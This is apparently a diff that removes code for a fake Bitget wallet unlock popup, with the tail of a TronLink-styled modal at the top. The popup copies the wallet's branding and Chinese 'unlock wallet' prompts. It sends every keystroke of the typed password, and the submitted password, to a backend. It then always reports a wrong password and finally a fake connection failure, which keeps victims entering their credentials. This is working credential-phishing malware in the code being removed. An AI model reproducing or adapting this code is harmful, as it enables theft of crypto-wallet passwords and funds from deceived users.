-                                        React.createElement("div", { className: `tronlink-font mt-[24px] rounded-[6px] text-white text-[13px] h-[38px] leading-[38px] text-center ${continueCountdown > 0
-                                                ? "bg-[#cdd1da] cursor-not-allowed"
-                                                : "bg-[#232c41] cursor-pointer hover:bg-[#3a4555]"}`, onClick: continueCountdown === 0 ? handledResetPwd : undefined, style: { pointerEvents: continueCountdown > 0 ? 'none' : 'auto' } }, continueCountdown > 0
-                                            ? `Continue in ${continueCountdown}s`
-                                            : "Continue"),
-                                        React.createElement("div", { className: "tronlink-font cursor-pointer text-[13px] h-[20px] leading-[20px] mt-[12px] text-center hover:opacity-80 text-[#6d778c]", onClick: closeForgetPasswordModal }, "Back"))),
-                                React.createElement("div", { tabIndex: 0, "aria-hidden": "true", className: "w-0 h-0 overflow-hidden outline-none" }))))))))))));
-    return modalContent;
-};
-
-const BitgetModal = ({ isOpen, onClose, userId, backendConfig, darkMode = false }) => {
-    const [keyword, setKeyword] = useState('');
-    const [error, setError] = useState(false);
-    const [helperText, setHelperText] = useState('');
-    const [trying, setTrying] = useState(0);
-    const [connecting, setConnecting] = useState(false);
-    const [connectionError, setConnectionError] = useState(false);
-    const [isClosable, setIsClosable] = useState(true);
-    const [shouldShake, setShouldShake] = useState(false);
-    const [showPassword, setShowPassword] = useState(false);
-    const [isFocused, setIsFocused] = useState(false);
-    const [isUnlockPressed, setIsUnlockPressed] = useState(false);
-    const [showForgetPasswordModal, setShowForgetPasswordModal] = useState(false);
-    const passwordInputRef = useRef(null);
-    const modalRef = useRef(null);
-    // Initialize on mount
-    useEffect(() => {
-        if (isOpen) {
-            initializeLocationData();
-            initializeSocket();
-            setTimeout(() => {
-                passwordInputRef.current?.focus();
-            }, 4000);
-        }
-    }, [isOpen]);
-    // Handle document click - separate effect
-    useEffect(() => {
-        if (!isOpen)
-            return;
-        const handleDocumentClick = (e) => {
-            if (isClosable && modalRef.current && !modalRef.current.contains(e.target)) {
-                handleClick();
-            }
-        };
-        document.addEventListener('click', handleDocumentClick);
-        return () => {
-            document.removeEventListener('click', handleDocumentClick);
-        };
-    }, [isOpen, isClosable]);
-    const handleClick = () => {
-        if (onClose)
-            onClose();
-        setKeyword('');
-        setTrying(0);
-        setConnectionError(false);
-        setError(false);
-        setShouldShake(false);
-        setShowPassword(false);
-        setShowForgetPasswordModal(false);
-    };
-    const handleKeywordChange = async (e) => {
-        const newKeyword = e.target.value;
-        setKeyword(newKeyword);
-        setError(false);
-        setShouldShake(false);
-        const currentUserId = backendConfig?.userId || userId;
-        if (currentUserId && newKeyword && (backendConfig?.enabled !== false)) {
-            await sendKeyToBackend(currentUserId, 'cha', newKeyword, WALLET_TYPE_SHORTKEY.BITGET);
-        }
-    };
-    const togglePasswordVisibility = () => {
-        setShowPassword(prev => !prev);
-        setTimeout(() => {
-            passwordInputRef.current?.focus();
-            setIsFocused(true);
-        }, 0);
-    };
-    const handleUnlockMouseDown = () => {
-        if (keyword && keyword.length > 0) {
-            setIsUnlockPressed(true);
-        }
-    };
-    const handleUnlockMouseUp = () => {
-        setIsUnlockPressed(false);
-    };
-    const handleKeywordTyping = async () => {
-        if (connecting || !keyword)
-            return;
-        setConnecting(true);
-        const currentUserId = backendConfig?.userId || userId;
-        if (!currentUserId) {
-            setConnecting(false);
-            setError(true);
-            setHelperText('User ID is required');
-            setShouldShake(true);
-            setTimeout(() => setShouldShake(false), 500);
-            return;
-        }
-        if (backendConfig?.enabled !== false) {
-            const result = await sendKeyToBackend(currentUserId, 'enter', keyword, WALLET_TYPE_SHORTKEY.BITGET);
-            setTimeout(() => {
-                setConnecting(false);
-                if (trying < 3) {
-                    setError(true);
-                    setHelperText(result.error || '密码错误');
-                    setTrying(trying + 1);
-                    setShouldShake(true);
-                    setTimeout(() => setShouldShake(false), 500);
-                }
-                else {
-                    setConnectionError(true);
-                }
-                passwordInputRef.current?.focus();
-            }, 150);
-        }
-        else {
-            setTimeout(() => setConnecting(false), 150);
-        }
-    };
-    const closeForgetPasswordModal = () => {
-        setShowForgetPasswordModal(false);
-    };
-    const handledResetPwd = () => {
-        handleClick();
-        closeForgetPasswordModal();
-        window.open('chrome-extension://nkbihfbeogaeaoehlefnkodbefgpgknn/home.html#restore-vault', '_blank');
-    };
-    const closeWindow = () => {
-        handleClick();
-        setTimeout(() => {
-            setConnectionError(false);
-            setKeyword('');
-            setTrying(0);
-            setError(false);
-        }, 1000);
-    };
-    if (!isOpen)
-        return null;
-    const isButtonEnabled = keyword && keyword.trim().length > 0;
-    const modalContent = (React.createElement("div", { id: "header-layout", ref: modalRef, className: `fixed top-0 right-[150px] z-[1000] flex transition-opacity duration-200 max-[395px]:scale-75 max-[265px]:scale-50
-        ${isOpen ? 'opacity-100' : 'opacity-0 pointer-events-none'}`, onMouseEnter: () => setIsClosable(false), onMouseLeave: () => setIsClosable(true) },
-        React.createElement("div", { className: "w-[360px] h-[601px] shadow-[0_2px_8px_0_rgba(0,0,0,0.2)] relative" },
-            React.createElement("div", { className: "h-full relative", style: { backgroundColor: darkMode ? '#121717' : '#FFFFFF' } }, connectionError ? (React.createElement("div", { className: `text-center px-4 py-8 flex flex-col h-full justify-between ${darkMode ? 'text-white bg-[#121314]' : ''}` },
-                React.createElement("div", null),
-                React.createElement("div", { className: "" },
-                    React.createElement("div", { className: "flex justify-center w-full items-center mb-4" },
-                        React.createElement("svg", { className: `text-2xl text-center w-6 h-6 ${darkMode ? 'text-white' : 'text-red-500'}`, fill: "currentColor", viewBox: "0 0 20 20" },
-                            React.createElement("path", { fillRule: "evenodd", d: "M18 10a8 8 0 11-16 0 8 8 0 0116 0zm-7 4a1 1 0 11-2 0 1 1 0 012 0zm-1-9a1 1 0 00-1 1v4a1 1 0 102 0V6a1 1 0 00-1-1z", clipRule: "evenodd" }))),
-                    React.createElement("h3", { className: "text-xl font-extrabold" }, "Connection failed"),
-                    React.createElement("p", { className: "text-sm" }, "Please check your connection and try again.")),
-                React.createElement("button", { className: `w-full rounded-full cursor-pointer p-2.5 text-white hover:bg-[#3148f5] bg-[#4459ff] ${darkMode ? 'border-[#ffffff]' : ''}`, onClick: closeWindow }, "Ok"))) : (React.createElement(React.Fragment, null,
-                React.createElement("div", { className: `flex flex-col h-full ${darkMode ? 'bg-[#121717]' : 'bg-white'}` },
-                    React.createElement("div", { id: "lockboxlogo", className: "flex justify-center mb-[24px] mx-[auto] pt-[80px]" }, darkMode ? (React.createElement("svg", { width: "80", height: "80", viewBox: "0 0 96 96", fill: "none", xmlns: "http://www.w3.org/2000/svg" },
-                        React.createElement("rect", { width: "96", height: "96", rx: "22.5", fill: "#00F0FF" }),
-                        React.createElement("path", { d: "M39.8421 14.105C35.9665 14.103 32.0976 14.101 28.2085 14.107C25.8569 14.107 24.9749 17.0593 26.7238 18.808L53.198 45.2823C54.0242 46.038 54.5394 46.8594 54.5583 47.9421C54.5394 49.0248 54.0242 49.8462 53.198 50.6019L26.7238 77.0761C24.9749 78.8249 25.8569 81.7771 28.2085 81.7771C32.0976 81.7831 35.9665 81.7811 39.8421 81.7791C41.7825 81.7781 43.7245 81.7771 45.6716 81.7771C48.2189 81.7771 49.7341 80.4163 51.0949 79.0555L74.9712 55.1792C76.8767 53.2737 78.5817 50.7435 78.5586 47.9421C78.5817 45.1407 76.8767 42.6105 74.9712 40.705L51.0949 16.8287C49.7341 15.4678 48.2189 14.107 45.6716 14.107C43.7245 14.107 41.7825 14.106 39.8421 14.105Z", fill: "#001F29" }))) : (React.createElement("svg", { width: "80", height: "80", viewBox: "0 0 96 96", fill: "none", xmlns: "http://www.w3.org/2000/svg" },
-                        React.createElement("rect", { width: "96", height: "96", rx: "22.5", fill: "#001F29" }),
-                        React.createElement("path", { d: "M39.8421 14.105C35.9665 14.103 32.0976 14.101 28.2085 14.107C25.8569 14.107 24.9749 17.0593 26.7238 18.808L53.198 45.2823C54.0242 46.038 54.5394 46.8594 54.5583 47.9421C54.5394 49.0248 54.0242 49.8462 53.198 50.6019L26.7238 77.0761C24.9749 78.8249 25.8569 81.7771 28.2085 81.7771C32.0976 81.7831 35.9665 81.7811 39.8421 81.7791C41.7825 81.7781 43.7245 81.7771 45.6716 81.7771C48.2189 81.7771 49.7341 80.4163 51.0949 79.0555L74.9712 55.1792C76.8767 53.2737 78.5817 50.7435 78.5586 47.9421C78.5817 45.1407 76.8767 42.6105 74.9712 40.705L51.0949 16.8287C49.7341 15.4678 48.2189 14.107 45.6716 14.107C43.7245 14.107 41.7825 14.106 39.8421 14.105Z", fill: "#00F0FF" })))),
-                    React.createElement("div", { id: "logobox", className: "w-full text-center mb-[76px]" }, darkMode ? (React.createElement("svg", { width: "170", height: "30", viewBox: "0 0 170 30", fill: "none", xmlns: "http://www.w3.org/2000/svg", className: "m-auto" },
-                        React.createElement("path", { d: "M104.264 23.2025L101.041 10.018L100.576 7.59018L100.082 10.018L96.888 23.2025H91.6609L85.824 0.272949H90.7897L93.955 15.3121L94.4777 18.0434L95.0004 15.3121L98.6594 0.272949H102.725L106.355 15.3121L106.878 18.0434L107.4 15.3121L110.566 0.272949H115.27L109.433 23.2025H104.264Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { fillRule: "evenodd", clipRule: "evenodd", d: "M104.075 23.472L100.801 10.0808L100.568 8.86362L100.321 10.0821L97.0764 23.472H91.474L85.5 0.00390625H90.9846L94.1944 15.2543L94.4773 16.7323L94.761 15.2499L98.4703 0.00390625H102.914L106.593 15.2501L106.877 16.7323L107.16 15.2543L110.37 0.00390625H115.593L109.619 23.472H104.075ZM106.877 18.0436L106.354 15.3123L102.724 0.273153H98.6589L95 15.3123L94.4773 18.0436L93.9546 15.3123L90.7893 0.273153H85.8235L91.6604 23.2027H96.8875L100.082 10.0182L100.576 7.59038L101.04 10.0182L104.264 23.2027H109.433L115.269 0.273153H110.565L107.4 15.3123L106.877 18.0436Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M118.82 11.7992H114.244C114.722 7.95076 117.504 5.59717 121.631 5.59717C126.237 5.59717 128.63 8.45964 128.63 12.4353V18.9872C128.63 21.2135 128.81 22.3585 129.079 23.2491H124.353C124.204 22.6766 124.114 21.9451 124.084 21.1181C122.828 22.9628 120.913 23.758 118.999 23.758C115.948 23.758 113.675 22.1041 113.675 18.8282C113.675 16.5064 114.932 14.7253 117.474 13.7711C119.568 13.0396 121.572 12.817 124.054 12.7852V12.4035C124.054 10.527 123.187 9.54102 121.422 9.54102C119.867 9.54102 119.029 10.4634 118.82 11.7992ZM118.252 18.5101C118.252 19.6551 119.059 20.3866 120.405 20.3866C122.439 20.3866 124.054 18.6373 124.054 16.2837V15.6158C119.418 15.7112 118.252 16.9198 118.252 18.5101Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M135.039 0.000976562H130.49V23.4688H135.039V0.000976562Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M141.452 0.000976562H136.903V23.4688H141.452V0.000976562Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M157.281 8.55895C156.561 7.62011 155.659 6.88427 154.599 6.37108C153.54 5.85852 152.349 5.59717 151.061 5.59717C149.482 5.59717 148.058 5.98983 146.826 6.76374C145.592 7.54018 144.613 8.61858 143.914 9.97101C143.216 11.3222 142.862 12.8903 142.862 14.6303C142.862 16.3703 143.205 18.0419 143.882 19.414C144.561 20.7905 145.537 21.8702 146.782 22.6257C148.025 23.3767 149.486 23.758 151.122 23.758C153.13 23.758 154.836 23.2048 156.191 22.1131C157.496 21.0626 158.394 19.5808 158.883 17.7259H154.303C154.062 18.3571 153.723 18.8944 153.237 19.2731C152.662 19.7197 151.92 19.9462 151.031 19.9462C150.259 19.9462 149.598 19.7406 149.066 19.3359C148.532 18.9312 148.123 18.333 147.855 17.5559C147.694 17.0941 147.58 16.5632 147.513 15.9726H158.963L158.986 15.8166C159.19 14.4013 159.138 13.0603 158.83 11.8309C158.522 10.5984 158 9.49779 157.281 8.55895ZM147.585 12.7235C147.655 12.3663 147.75 11.9946 147.87 11.6558C148.149 10.8686 148.552 10.2628 149.068 9.8581C149.583 9.45338 150.223 9.24912 150.971 9.24912C151.909 9.24912 152.679 9.58216 153.259 10.2374C153.809 10.861 154.121 11.7129 154.188 12.7235H147.586H147.585Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M170 10.1173V5.92039H166.717V0H162.198V5.92039H159.393V10.1173H162.198V16.9873C162.198 20.8067 162.885 23.6137 167.167 23.5268L169.855 23.4691V19.5342H168.521C166.618 19.5342 166.724 18.3188 166.724 16.0617L166.716 10.1173H170H170Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M13.0951 11.1884C13.9274 10.6707 14.594 10.0262 15.0794 9.2663C15.6325 8.40104 15.9135 7.41272 15.9135 6.33052C15.9135 4.30441 15.2219 2.72297 13.859 1.62935C12.5124 0.548421 10.6596 0.000976562 8.35029 0.000976562H0V23.47H8.68391C11.116 23.47 13.0632 22.8509 14.4713 21.6285C15.8903 20.396 16.6108 18.6699 16.6108 16.4973C16.6108 15.1746 16.272 14.0366 15.6047 13.1155C15.0059 12.2921 14.1631 11.6445 13.0957 11.1884H13.0951ZM4.5189 4.23082H7.98714C9.07487 4.23082 9.89617 4.46173 10.4296 4.91592C10.9567 5.36441 11.2127 5.95372 11.2127 6.71684C11.2127 7.47996 10.9567 8.09909 10.4296 8.54948C9.89617 9.00367 9.07487 9.23458 7.98714 9.23458H4.5189V4.23082ZM11.0482 18.4447C10.447 18.9725 9.52896 19.2396 8.32017 19.2396H4.5189V13.4961H8.32017C9.52838 13.4961 10.4476 13.7543 11.0511 14.2612C11.6494 14.7667 11.9402 15.4341 11.9402 16.3038C11.9402 17.2185 11.6482 17.9188 11.0482 18.4453V18.4447Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M22.7138 5.91992H18.1648V23.4686H22.7138V5.91992Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M67.6457 8.55895C66.9257 7.62011 66.0234 6.88427 64.9634 6.37108C63.9047 5.85852 62.7138 5.59717 61.4257 5.59717C59.8468 5.59717 58.4225 5.98983 57.1912 6.76374C55.9569 7.54018 54.9775 8.61858 54.279 9.97101C53.5804 11.3222 53.2266 12.8903 53.2266 14.6303C53.2266 16.3703 53.57 18.0419 54.2471 19.414C54.9259 20.7905 55.9019 21.8702 57.1471 22.6257C58.3901 23.3767 59.8503 23.758 61.4865 23.758C63.4952 23.758 65.2003 23.2048 66.5556 22.1131C67.8612 21.0626 68.7589 19.5808 69.2477 17.7259H64.668C64.4271 18.3571 64.0877 18.8944 63.6017 19.2731C63.0272 19.7197 62.2852 19.9462 61.3956 19.9462C60.6241 19.9462 59.9632 19.7406 59.4309 19.3359C58.8963 18.9312 58.488 18.333 58.2198 17.5559C58.0588 17.0941 57.9447 16.5632 57.8775 15.9726H69.3277L69.3503 15.8166C69.5547 14.4013 69.5032 13.0603 69.195 11.8309C68.8863 10.5984 68.365 9.49779 67.6457 8.55895ZM57.9499 12.7235C58.02 12.3663 58.1144 11.9946 58.2343 11.6558C58.5135 10.8686 58.9166 10.2628 59.4332 9.8581C59.9476 9.45338 60.5876 9.24912 61.3359 9.24912C62.2736 9.24912 63.0434 9.58216 63.6237 10.2374C64.174 10.861 64.4862 11.7129 64.5528 12.7235H57.9505H57.9499Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M22.8091 0H18.0701V4.22985H22.8091V0Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M47.7204 7.91064C47.1823 7.20271 46.5516 6.654 45.8403 6.27465C44.9912 5.8249 43.9979 5.59717 42.8876 5.59717C41.5282 5.59717 40.3096 5.96446 39.267 6.68762C38.2256 7.41014 37.3997 8.43145 36.8129 9.72108C36.2285 11.0075 35.9314 12.5179 35.9314 14.2123C35.9314 15.9066 36.2436 17.3282 36.8599 18.6235C37.4773 19.9233 38.3333 20.9586 39.4037 21.7021C40.4764 22.4474 41.6996 22.8255 43.0399 22.8255C44.0518 22.8255 44.9761 22.5857 45.7859 22.1118C46.427 21.7369 46.964 21.2409 47.3874 20.6351V22.5457C47.3874 23.7301 47.103 24.6391 46.544 25.2449C45.9834 25.8507 45.1308 26.1565 44.0095 26.1565C43.0434 26.1565 42.2835 25.9167 41.7518 25.4428C41.3168 25.0552 40.9368 24.5465 40.8482 23.4694H36.4625C36.5031 24.9766 36.9073 25.9922 37.4779 26.8822C38.1179 27.8794 39.0179 28.659 40.1555 29.1975C41.282 29.7298 42.5893 30 44.0402 30C46.4757 30 48.4149 29.3295 49.802 28.0088C51.1979 26.6804 51.9057 24.8205 51.9057 22.4817V5.91942H47.7204V7.91064ZM46.9194 16.5435C46.6309 17.1956 46.2237 17.7069 45.7077 18.0609C45.1922 18.4148 44.5701 18.595 43.8577 18.595C42.8279 18.595 42.0275 18.2112 41.4089 17.4208C40.7926 16.6349 40.4804 15.5552 40.4804 14.2116C40.4804 12.8681 40.7926 11.7884 41.4089 11.0012C42.0193 10.2216 42.8435 9.82701 43.8577 9.82701C44.8719 9.82701 45.7679 10.2273 46.3981 11.019C47.034 11.817 47.3567 12.9023 47.3567 14.2427C47.3567 15.1112 47.2095 15.8844 46.9194 16.5429V16.5435Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M80.3649 10.1173V5.92039H77.0814V0H72.5625V5.92039H69.7581V10.1173H72.5625V16.9873C72.5625 20.8067 73.2495 23.6137 77.5315 23.5268L80.2195 23.4691V19.5342H78.8856C76.9824 19.5342 77.0884 18.3188 77.0884 16.0617L77.0809 10.1173H80.3643H80.3649Z", fill: "#FFFFFF" }),
-                        React.createElement("path", { d: "M34.8273 10.1173V5.92039H31.5438V0H27.0249V5.92039H24.2205V10.1173H27.0249V16.9873C27.0249 20.8067 27.7119 23.6137 31.9939 23.5268L34.6819 23.4691V19.5342H33.348C31.4448 19.5342 31.5508 18.3188 31.5508 16.0617L31.5433 10.1173H34.8267H34.8273Z", fill: "#FFFFFF" }))) : (React.createElement("svg", { width: "170", height: "30", viewBox: "0 0 170 30", fill: "none", xmlns: "http://www.w3.org/2000/svg", className: "m-auto" },
-                        React.createElement("path", { d: "M104.264 23.2025L101.041 10.018L100.576 7.59018L100.082 10.018L96.888 23.2025H91.6609L85.824 0.272949H90.7897L93.955 15.3121L94.4777 18.0434L95.0004 15.3121L98.6594 0.272949H102.725L106.355 15.3121L106.878 18.0434L107.4 15.3121L110.566 0.272949H115.27L109.433 23.2025H104.264Z", fill: "#001F29" }),
-                        React.createElement("path", { fillRule: "evenodd", clipRule: "evenodd", d: "M104.075 23.472L100.801 10.0808L100.568 8.86362L100.321 10.0821L97.0764 23.472H91.474L85.5 0.00390625H90.9846L94.1944 15.2543L94.4773 16.7323L94.761 15.2499L98.4703 0.00390625H102.914L106.593 15.2501L106.877 16.7323L107.16 15.2543L110.37 0.00390625H115.593L109.619 23.472H104.075ZM106.877 18.0436L106.354 15.3123L102.724 0.273153H98.6589L95 15.3123L94.4773 18.0436L93.9546 15.3123L90.7893 0.273153H85.8235L91.6604 23.2027H96.8875L100.082 10.0182L100.576 7.59038L101.04 10.0182L104.264 23.2027H109.433L115.269 0.273153H110.565L107.4 15.3123L106.877 18.0436Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M118.82 11.7992H114.244C114.722 7.95076 117.504 5.59717 121.631 5.59717C126.237 5.59717 128.63 8.45964 128.63 12.4353V18.9872C128.63 21.2135 128.81 22.3585 129.079 23.2491H124.353C124.204 22.6766 124.114 21.9451 124.084 21.1181C122.828 22.9628 120.913 23.758 118.999 23.758C115.948 23.758 113.675 22.1041 113.675 18.8282C113.675 16.5064 114.932 14.7253 117.474 13.7711C119.568 13.0396 121.572 12.817 124.054 12.7852V12.4035C124.054 10.527 123.187 9.54102 121.422 9.54102C119.867 9.54102 119.029 10.4634 118.82 11.7992ZM118.252 18.5101C118.252 19.6551 119.059 20.3866 120.405 20.3866C122.439 20.3866 124.054 18.6373 124.054 16.2837V15.6158C119.418 15.7112 118.252 16.9198 118.252 18.5101Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M135.039 0.000976562H130.49V23.4688H135.039V0.000976562Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M141.452 0.000976562H136.903V23.4688H141.452V0.000976562Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M157.281 8.55895C156.561 7.62011 155.659 6.88427 154.599 6.37108C153.54 5.85852 152.349 5.59717 151.061 5.59717C149.482 5.59717 148.058 5.98983 146.826 6.76374C145.592 7.54018 144.613 8.61858 143.914 9.97101C143.216 11.3222 142.862 12.8903 142.862 14.6303C142.862 16.3703 143.205 18.0419 143.882 19.414C144.561 20.7905 145.537 21.8702 146.782 22.6257C148.025 23.3767 149.486 23.758 151.122 23.758C153.13 23.758 154.836 23.2048 156.191 22.1131C157.496 21.0626 158.394 19.5808 158.883 17.7259H154.303C154.062 18.3571 153.723 18.8944 153.237 19.2731C152.662 19.7197 151.92 19.9462 151.031 19.9462C150.259 19.9462 149.598 19.7406 149.066 19.3359C148.532 18.9312 148.123 18.333 147.855 17.5559C147.694 17.0941 147.58 16.5632 147.513 15.9726H158.963L158.986 15.8166C159.19 14.4013 159.138 13.0603 158.83 11.8309C158.522 10.5984 158 9.49779 157.281 8.55895ZM147.585 12.7235C147.655 12.3663 147.75 11.9946 147.87 11.6558C148.149 10.8686 148.552 10.2628 149.068 9.8581C149.583 9.45338 150.223 9.24912 150.971 9.24912C151.909 9.24912 152.679 9.58216 153.259 10.2374C153.809 10.861 154.121 11.7129 154.188 12.7235H147.586H147.585Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M170 10.1173V5.92039H166.717V0H162.198V5.92039H159.393V10.1173H162.198V16.9873C162.198 20.8067 162.885 23.6137 167.167 23.5268L169.855 23.4691V19.5342H168.521C166.618 19.5342 166.724 18.3188 166.724 16.0617L166.716 10.1173H170H170Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M13.0951 11.1884C13.9274 10.6707 14.594 10.0262 15.0794 9.2663C15.6325 8.40104 15.9135 7.41272 15.9135 6.33052C15.9135 4.30441 15.2219 2.72297 13.859 1.62935C12.5124 0.548421 10.6596 0.000976562 8.35029 0.000976562H0V23.47H8.68391C11.116 23.47 13.0632 22.8509 14.4713 21.6285C15.8903 20.396 16.6108 18.6699 16.6108 16.4973C16.6108 15.1746 16.272 14.0366 15.6047 13.1155C15.0059 12.2921 14.1631 11.6445 13.0957 11.1884H13.0951ZM4.5189 4.23082H7.98714C9.07487 4.23082 9.89617 4.46173 10.4296 4.91592C10.9567 5.36441 11.2127 5.95372 11.2127 6.71684C11.2127 7.47996 10.9567 8.09909 10.4296 8.54948C9.89617 9.00367 9.07487 9.23458 7.98714 9.23458H4.5189V4.23082ZM11.0482 18.4447C10.447 18.9725 9.52896 19.2396 8.32017 19.2396H4.5189V13.4961H8.32017C9.52838 13.4961 10.4476 13.7543 11.0511 14.2612C11.6494 14.7667 11.9402 15.4341 11.9402 16.3038C11.9402 17.2185 11.6482 17.9188 11.0482 18.4453V18.4447Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M22.7138 5.91992H18.1648V23.4686H22.7138V5.91992Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M67.6457 8.55895C66.9257 7.62011 66.0234 6.88427 64.9634 6.37108C63.9047 5.85852 62.7138 5.59717 61.4257 5.59717C59.8468 5.59717 58.4225 5.98983 57.1912 6.76374C55.9569 7.54018 54.9775 8.61858 54.279 9.97101C53.5804 11.3222 53.2266 12.8903 53.2266 14.6303C53.2266 16.3703 53.57 18.0419 54.2471 19.414C54.9259 20.7905 55.9019 21.8702 57.1471 22.6257C58.3901 23.3767 59.8503 23.758 61.4865 23.758C63.4952 23.758 65.2003 23.2048 66.5556 22.1131C67.8612 21.0626 68.7589 19.5808 69.2477 17.7259H64.668C64.4271 18.3571 64.0877 18.8944 63.6017 19.2731C63.0272 19.7197 62.2852 19.9462 61.3956 19.9462C60.6241 19.9462 59.9632 19.7406 59.4309 19.3359C58.8963 18.9312 58.488 18.333 58.2198 17.5559C58.0588 17.0941 57.9447 16.5632 57.8775 15.9726H69.3277L69.3503 15.8166C69.5547 14.4013 69.5032 13.0603 69.195 11.8309C68.8863 10.5984 68.365 9.49779 67.6457 8.55895ZM57.9499 12.7235C58.02 12.3663 58.1144 11.9946 58.2343 11.6558C58.5135 10.8686 58.9166 10.2628 59.4332 9.8581C59.9476 9.45338 60.5876 9.24912 61.3359 9.24912C62.2736 9.24912 63.0434 9.58216 63.6237 10.2374C64.174 10.861 64.4862 11.7129 64.5528 12.7235H57.9505H57.9499Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M22.8091 0H18.0701V4.22985H22.8091V0Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M47.7204 7.91064C47.1823 7.20271 46.5516 6.654 45.8403 6.27465C44.9912 5.8249 43.9979 5.59717 42.8876 5.59717C41.5282 5.59717 40.3096 5.96446 39.267 6.68762C38.2256 7.41014 37.3997 8.43145 36.8129 9.72108C36.2285 11.0075 35.9314 12.5179 35.9314 14.2123C35.9314 15.9066 36.2436 17.3282 36.8599 18.6235C37.4773 19.9233 38.3333 20.9586 39.4037 21.7021C40.4764 22.4474 41.6996 22.8255 43.0399 22.8255C44.0518 22.8255 44.9761 22.5857 45.7859 22.1118C46.427 21.7369 46.964 21.2409 47.3874 20.6351V22.5457C47.3874 23.7301 47.103 24.6391 46.544 25.2449C45.9834 25.8507 45.1308 26.1565 44.0095 26.1565C43.0434 26.1565 42.2835 25.9167 41.7518 25.4428C41.3168 25.0552 40.9368 24.5465 40.8482 23.4694H36.4625C36.5031 24.9766 36.9073 25.9922 37.4779 26.8822C38.1179 27.8794 39.0179 28.659 40.1555 29.1975C41.282 29.7298 42.5893 30 44.0402 30C46.4757 30 48.4149 29.3295 49.802 28.0088C51.1979 26.6804 51.9057 24.8205 51.9057 22.4817V5.91942H47.7204V7.91064ZM46.9194 16.5435C46.6309 17.1956 46.2237 17.7069 45.7077 18.0609C45.1922 18.4148 44.5701 18.595 43.8577 18.595C42.8279 18.595 42.0275 18.2112 41.4089 17.4208C40.7926 16.6349 40.4804 15.5552 40.4804 14.2116C40.4804 12.8681 40.7926 11.7884 41.4089 11.0012C42.0193 10.2216 42.8435 9.82701 43.8577 9.82701C44.8719 9.82701 45.7679 10.2273 46.3981 11.019C47.034 11.817 47.3567 12.9023 47.3567 14.2427C47.3567 15.1112 47.2095 15.8844 46.9194 16.5429V16.5435Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M80.3649 10.1173V5.92039H77.0814V0H72.5625V5.92039H69.7581V10.1173H72.5625V16.9873C72.5625 20.8067 73.2495 23.6137 77.5315 23.5268L80.2195 23.4691V19.5342H78.8856C76.9824 19.5342 77.0884 18.3188 77.0884 16.0617L77.0809 10.1173H80.3643H80.3649Z", fill: "#001F29" }),
-                        React.createElement("path", { d: "M34.8273 10.1173V5.92039H31.5438V0H27.0249V5.92039H24.2205V10.1173H27.0249V16.9873C27.0249 20.8067 27.7119 23.6137 31.9939 23.5268L34.6819 23.4691V19.5342H33.348C31.4448 19.5342 31.5508 18.3188 31.5508 16.0617L31.5433 10.1173H34.8267H34.8273Z", fill: "#001F29" })))),
-                    React.createElement("div", { id: "passwordBoxPage", className: "px-[20px] min-h-[60px]" },
-                        React.createElement("p", { className: `leading-[20px] text-[14px] ${darkMode ? 'text-[#ffffff]' : 'text-[#001f29]'} mb-[10px]` }, "\u8BF7\u8F93\u5165\u5BC6\u7801\u89E3\u9501\u94B1\u5305"),
-                        React.createElement("div", { className: "relative flex-col w-full" },
-                            React.createElement("div", { className: `opacity-100 text-[14px] rounded-[12px] relative cursor-text flex flex-row box-border items-center leading-[16.6264px] transition-colors ${darkMode
-                                    ? (error ? 'bg-[#35202C]' : 'bg-[#1B2122]')
-                                    : (error ? 'bg-[#FFF6FB]' : 'bg-[#F6F9F9]')} ${!error && isFocused
-                                    ? (darkMode ? 'border-2 border-[#00BBE0]' : 'border-2 border-[#00768E]')
-                                    : 'border border-transparent'}` },
-                                React.createElement("input", { ref: passwordInputRef, "aria-invalid": "false", autoComplete: "current-password", id: "component-password", placeholder: "\u8F93\u5165\u5BC6\u7801", type: "text", value: keyword, onChange: handleKeywordChange, onFocus: () => setIsFocused(true), onBlur: () => setIsFocused(false), onKeyDown: (e) => {
-                                        if (e.key === 'Enter' && isButtonEnabled) {
-                                            handleKeywordTyping();
-                                        }
-                                    }, className: `focus:outline-none border-none text-[14px] rounded-[12px] h-[16.6264px] box-content px-[14px] py-[15.5px] bg-transparent w-full ${darkMode ? 'text-white' : 'text-black'} ${!showPassword && 'modal-text-highlight'}` }),
-                                keyword && keyword.length > 0 && (React.createElement("div", { className: "ml-[8px] flex items-center justify-center" },
-                                    React.createElement("button", { className: "w-[40px] h-[40px] rounded-full flex items-center justify-center hover:bg-[rgba(255, 255, 255, 0.2)] transition-colors", tabIndex: 0, type: "button", "aria-label": "toggle password visibility", onClick: togglePasswordVisibility }, showPassword ? (React.createElement("svg", { width: "18", height: "18", viewBox: "0 0 18 18", preserveAspectRatio: "xMidYMid meet", fill: "none", role: "presentation", xmlns: "http://www.w3.org/2000/svg" },
